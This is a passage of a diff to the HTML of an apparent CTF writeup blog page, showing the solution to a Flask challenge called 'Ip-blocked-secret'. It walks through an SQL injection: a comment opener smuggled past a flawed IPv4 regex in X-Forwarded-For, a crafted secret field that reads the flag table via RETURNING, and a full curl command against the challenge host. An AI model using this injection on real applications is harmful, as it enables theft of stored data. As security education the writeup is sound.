-    
-    secret = secret.replace(&quot;'&quot;, &quot;''&quot;)
-    cur = g.db.execute(f&quot;&quot;&quot;
-        INSERT INTO secrets (ip, secret)
-        VALUES ('{ip}', '{secret}')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-    &quot;&quot;&quot;)
-    session[&quot;sid&quot;] = cur.fetchone()[&quot;id&quot;]
-    g.db.commit()
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">@app.post(&quot;/set&quot;)</span><br><span class="line">def set():</span><br><span class="line">    ip = request.headers.get(&quot;X-Forwarded-For&quot;, request.remote_addr)</span><br><span class="line">    secret = request.form.get(&quot;secret&quot;, &quot;&quot;)</span><br><span class="line">    if not IPV4_RE.fullmatch(ip):</span><br><span class="line">        return &quot;Invalid IP&quot;, 400</span><br><span class="line">    </span><br><span class="line">    secret = secret.replace(&quot;&#x27;&quot;, &quot;&#x27;&#x27;&quot;)</span><br><span class="line">    cur = g.db.execute(f&quot;&quot;&quot;</span><br><span class="line">        INSERT INTO secrets (ip, secret)</span><br><span class="line">        VALUES (&#x27;&#123;ip&#125;&#x27;, &#x27;&#123;secret&#125;&#x27;)</span><br><span class="line">        ON CONFLICT(ip) DO UPDATE SET</span><br><span class="line">            secret = excluded.secret</span><br><span class="line">        RETURNING id</span><br><span class="line">    &quot;&quot;&quot;)</span><br><span class="line">    session[&quot;sid&quot;] = cur.fetchone()[&quot;id&quot;]</span><br><span class="line">    g.db.commit()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Other tidbits to understand-:</li>
 <li>The regex is flawed because <code>.</code> is a special character in regex and should be escaped leaving us a sink that allows us to pass special characters instead of ipv4 addresses.-:</li>
@@ -835,207 +306,45 @@ def set():
 dot.re.ASCII: Restricts the \d shorthand to match only standard ASCII digits [0-9] instead of all Unicode digits.
 So you can pass <code>...</code> or in our case <code>'/*</code> to exploit the sql injection</p>
 </blockquote>
-<pre><code class="language-regex">re.compile(r&quot;\d{,3}.\d{,3}.\d{,3}.\d{,3}&quot;, re.ASCII)
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">re.compile(r&quot;\d&#123;,3&#125;.\d&#123;,3&#125;.\d&#123;,3&#125;.\d&#123;,3&#125;&quot;, re.ASCII)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The body <code>secret</code> replaces any quote <code>'</code> with <code>''</code> making sql injection impossible with quotes for now (I think).</li>
 </ul>
-<pre><code class="language-python3">secret = secret.replace(&quot;'&quot;, &quot;''&quot;)
-</code></pre>
+ <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">secret = secret.replace(&quot;&#x27;&quot;, &quot;&#x27;&#x27;&quot;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Exploiting it-:</li>
 <li>Firstly, we pass <code>'/*</code> to <code>X-Forwarded-For</code> to do multi line comments and also because we can close it unlike <code>--</code>.I'll pass the payload in it to show you the visual idea instead of just imagining it.</li>
 </ul>
-<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
-        VALUES (''/*---everything is on comment mode for now', '{secret}')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> secrets (ip, secret)</span><br><span class="line">        <span class="keyword">VALUES</span> (<span class="string">&#x27;&#x27;</span><span class="comment">/*---everything is on comment mode for now&#x27;, &#x27;&#123;secret&#125;&#x27;)</span></span><br><span class="line"><span class="comment">        ON CONFLICT(ip) DO UPDATE SET</span></span><br><span class="line"><span class="comment">            secret = excluded.secret</span></span><br><span class="line"><span class="comment">        RETURNING id</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Then, we start the payload secret with <code>*/</code> to close our long comment and normalize the insert statement because only two values are required which elimates the trailing quotes<code>'</code> and the comma leaving us like this-:</li>
 </ul>
-<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
-        VALUES (''/*', '*/')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> secrets (ip, secret)</span><br><span class="line">        <span class="keyword">VALUES</span> (<span class="string">&#x27;&#x27;</span><span class="comment">/*&#x27;, &#x27;*/</span><span class="string">&#x27;)</span></span><br><span class="line"><span class="string">        ON CONFLICT(ip) DO UPDATE SET</span></span><br><span class="line"><span class="string">            secret = excluded.secret</span></span><br><span class="line"><span class="string">        RETURNING id</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Perfecting the statement for two values and end the statement with a comma and a multiline  comment. I added double quotes because it allows us to call an sqlite column from a table-:</li>
 </ul>
-<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
-        VALUES (''/*', '*/,&quot;id&quot;)/*')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> secrets (ip, secret)</span><br><span class="line">        <span class="keyword">VALUES</span> (<span class="string">&#x27;&#x27;</span><span class="comment">/*&#x27;, &#x27;*/</span>,&quot;id&quot;)<span class="comment">/*&#x27;)</span></span><br><span class="line"><span class="comment">        ON CONFLICT(ip) DO UPDATE SET</span></span><br><span class="line"><span class="comment">            secret = excluded.secret</span></span><br><span class="line"><span class="comment">        RETURNING id</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>The next step is to insert a subquery with the second insert value argument to read flag from flag.</li>
 </ul>
 <blockquote>
 <p>While inserting the flag value, it will get saved in column secret which can also return later and read in our cookie</p>
 </blockquote>
-<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
-        VALUES (''/*', '*/,(SELECT &quot;flag&quot; from flag))/*')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> secrets (ip, secret)</span><br><span class="line">        <span class="keyword">VALUES</span> (<span class="string">&#x27;&#x27;</span><span class="comment">/*&#x27;, &#x27;*/</span>,(<span class="keyword">SELECT</span> &quot;flag&quot; <span class="keyword">from</span> flag))<span class="comment">/*&#x27;)</span></span><br><span class="line"><span class="comment">        ON CONFLICT(ip) DO UPDATE SET</span></span><br><span class="line"><span class="comment">            secret = excluded.secret</span></span><br><span class="line"><span class="comment">        RETURNING id</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Lastly, the keyword <code>RETURNING</code> allows us to return values in <code>sqlite3</code> which is  useful.We can also return another column as another e.g <code>secret</code> instead of id.</li>
 </ul>
-<pre><code class="language-sql">RETURNING secret as id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">RETURNING secret <span class="keyword">as</span> id</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Final visual idea-:</li>
 </ul>
-<pre><code class="language-sql">INSERT INTO secrets (ip, secret)
-        VALUES (''/*', '*/,(SELECT &quot;flag&quot; from flag)) RETURNING secret as id/*')
-        ON CONFLICT(ip) DO UPDATE SET
-            secret = excluded.secret
-        RETURNING id
-</code></pre>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> secrets (ip, secret)</span><br><span class="line">        <span class="keyword">VALUES</span> (<span class="string">&#x27;&#x27;</span><span class="comment">/*&#x27;, &#x27;*/</span>,(<span class="keyword">SELECT</span> &quot;flag&quot; <span class="keyword">from</span> flag)) RETURNING secret <span class="keyword">as</span> id<span class="comment">/*&#x27;)</span></span><br><span class="line"><span class="comment">        ON CONFLICT(ip) DO UPDATE SET</span></span><br><span class="line"><span class="comment">            secret = excluded.secret</span></span><br><span class="line"><span class="comment">        RETURNING id</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Curling time-:</li>
 </ul>
-<pre><code class="language-bash">curl -v http://34.170.146.252:23733/set -H &quot;X-Forwarded-For: '/*&quot; -d 'secret=*/,(SELECT &quot;flag&quot; from flag)) RETURNING secret as id/*'
-</code></pre>
-<img width="910" height="267" alt="image" src="https://github.com/user-attachments/assets/1b9952b3-1eb2-40d6-a57e-dde7910233dd" />
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl <span class="attr">-v</span> http://34.170.146.252:23733/set <span class="attr">-H</span> <span class="string">&quot;X-Forwarded-For: &#x27;/*&quot;</span> <span class="attr">-d</span> <span class="string">&#x27;secret=*/,(SELECT &quot;flag&quot; from flag)) RETURNING secret as id/*&#x27;</span></span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/1b9952b3-1eb2-40d6-a57e-dde7910233dd'><img width="910" height="267" alt="image" src="https://github.com/user-attachments/assets/1b9952b3-1eb2-40d6-a57e-dde7910233dd" />
 <ul>
 <li>Flag-:</li>
-</ul>
-<img width="768" height="55" alt="image" src="https://github.com/user-attachments/assets/32f4c664-6ac4-413c-80dd-1e0898d5acfd" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/32f4c664-6ac4-413c-80dd-1e0898d5acfd'><img width="768" height="55" alt="image" src="https://github.com/user-attachments/assets/32f4c664-6ac4-413c-80dd-1e0898d5acfd" />
 <hr>
-
-              
-              <section class="more-writeups" aria-labelledby="more-writeups-title">
-  <div class="mw-head">
-    <h2 id="more-writeups-title">More Writeups</h2>
-    <a class="mw-all" href="/#ctf-competitions">All CTF Competitions &rarr;</a>
-  </div>
-  <div class="mw-grid">
-<a class="mw-card" href="/posts/ctf/BICTF2024/writeup.html" title="BICTF2024">
-  <span class="mw-tag">BICTF2024</span>
-  <span class="mw-title">BICTF2024</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/BroncoCTF25/writeup.html" title="BroncoCTF25">
-  <span class="mw-tag">BroncoCTF25</span>
-  <span class="mw-title">BroncoCTF25</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/BsidesCTF/2025/writeup.html" title="2025">
-  <span class="mw-tag">BsidesCTF</span>
-  <span class="mw-title">2025</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/BsidesMumbai/writeup.html" title="BsidesMumbai">
-  <span class="mw-tag">BsidesMumbai</span>
-  <span class="mw-title">BsidesMumbai</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/Buckeye2024/writeup.html" title="Buckeye2024">
-  <span class="mw-tag">Buckeye2024</span>
-  <span class="mw-title">Buckeye2024</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/CTF-CREATION/HackconCTF25/writeup.html" title="HackconCTF25">
-  <span class="mw-tag">CTF-CREATION</span>
-  <span class="mw-title">HackconCTF25</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-  </div>
-  
-</section>
-              
-              <footer class="site-foot">
-                <span>&copy; 2027 SENSEIXENUS</span>
-                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
-              </footer>
-            </section>
-          </div>
-
-        </div>
-      </main>
-    </div>
-  </div>
-
-  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
-
-  <nav class="taskbar" aria-label="Taskbar">
-    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
-      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-    </button>
-    <span class="tb-sep" aria-hidden="true"></span>
-    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
-      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
-      <span class="task-label">File Explorer</span>
-    </button>
-
-    <div class="tray">
-      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
-        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
-        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
-      </button>
-      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
-      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
-    </div>
-  </nav>
-
-  <div class="start-menu" id="startMenu" aria-hidden="true">
-    <div class="sm-left">
-      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
-      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
-      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
-      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
-      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
-      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
-      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
-    </div>
-    <div class="sm-right">
-      <div class="sm-user">
-        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
-        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
-      </div>
-      <div class="sm-sep" aria-hidden="true"></div>
-      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
-      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
-      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
-      <div class="sm-shutdown">
-        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
-      </div>
-    </div>
-  </div>
-
-  <div class="modal" id="closeModal" aria-hidden="true">
-    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
-      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
-      <div class="dialog-body">
-        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
-        <div>
-          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
-          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
-        </div>
-      </div>
-      <div class="dialog-actions">
-        <button class="btn" type="button" data-close-modal>Cancel</button>
-        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
-      </div>
-    </div>
-  </div>
-
-  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
-    <div class="shutdown-inner">
-      <div class="spinner" aria-hidden="true"></div>
-      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
-      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
-    </div>
-  </div>
-
-  <div class="toast" id="toast" role="status" aria-live="polite"></div>
-
-  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
-  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
-</body>
-</html>
+<div id="paginator"></div></div><div id="post-footer"><div id="pages"><div class="footer-link" style="width: 50%;text-align:right;border-right:1px #fe2 solid"><a href="/posts/Notes/Web/Cache_Deception.html">← Next Web Cache Deception</a></div><div class="footer-link" style="width: 50%;right:1px;border-left:1px #fe2 solid"><a href="/posts/Notes/CLOUD/AWS/Enumeration/cloud_breach.html">Cloud Breach Prev →</a></div></div></div></div><div class="bottom-btn"><div><a class="i-top" id="to-top" onClick="scrolls.scrolltop();" title="To Top" style="opacity: 0; display: none;">∧ </a><a class="i-index" id="to-index" onClick="tocControl.change()" title="To Catalog"><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span></a><a class="i-color" id="color-mode" onClick="colorMode.change()" title="Change Theme"></a><a onclick="BgmControl()"><svg id="bgm-control" viewBox="0 0 30 34" fill="currentColor" style="width: 24px; transition: transform .3s;margin-top: 4px"><path d="M25.998 23.422V11.29h3.999v12.132h-3.999zM19.497 6.234h4.001v22.243h-4.001V6.234zM12.998.867h4v32.978h-4V.867zm-6.5 5.367h4.001v22.243H6.498V6.234zm-6.5 5.056h4v12.132h-4V11.29z"></path></svg><audio id="bgm" src="/audio/bgm.mp3" loop crossorigin="anonymous"> </audio></a></div></div></article><aside><div id="about"><a href="/" id="logo"><img src="/images/avatar.jpg" alt="root💀senseicat:~#" style="margin:0;border-radius:8px;"></a><h1 id="Dr"><a href="/">SENSEIXENUS</a></h1><div id="description"><p>Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.</p></div><div id="social-links"><a class="social" target="_blank" rel="noopener" href="https://github.com/SENSEiXENUS"><i class="fab fa-github" alt="GitHub"></i></a><a class="social" target="_blank" rel="noopener" href="https://twitter.com/sense1xenus"><i class="fab fa-twitter" alt="X"></i></a><a class="social" href="/atom.xml"><i class="fa fa-rss" alt="RSS"></i></a></div></div><div id="aside-block"><div id="toc-div"><h1>Catalog</h1><ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#alpacadaily"><span class="toc-number">1.</span> <span class="toc-text">AlpacaDaily</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#emojify"><span class="toc-number">2.</span> <span class="toc-text">Emojify</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#alpaca-bank"><span class="toc-number">3.</span> <span class="toc-text">Alpaca Bank</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#cat"><span class="toc-number">4.</span> <span class="toc-text">Cat</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#omnikuji"><span class="toc-number">5.</span> <span class="toc-text">Omnikuji</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#log-viewer"><span class="toc-number">6.</span> <span class="toc-text">Log Viewer</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ip-blocked-secret"><span class="toc-number">7.</span> <span class="toc-text">Ip-blocked-secret</span></a></li></ol></div></div><footer><nobr>Published with <a target="_blank" rel="noopener" href="http://hexo.io">Hexo</a></nobr><wbr><nobr> Theme <a target="_blank" rel="noopener" href="https://github.com/Yue-plus/hexo-theme-arknights">Arknights</a></nobr><wbr><nobr> by <a target="_blank" rel="noopener" href="https://github.com/Yue-plus">Yue_plus</a></nobr></footer></aside></main><canvas id="canvas-dust"></canvas><script defer src="/js/slide.js"></script></body></html>
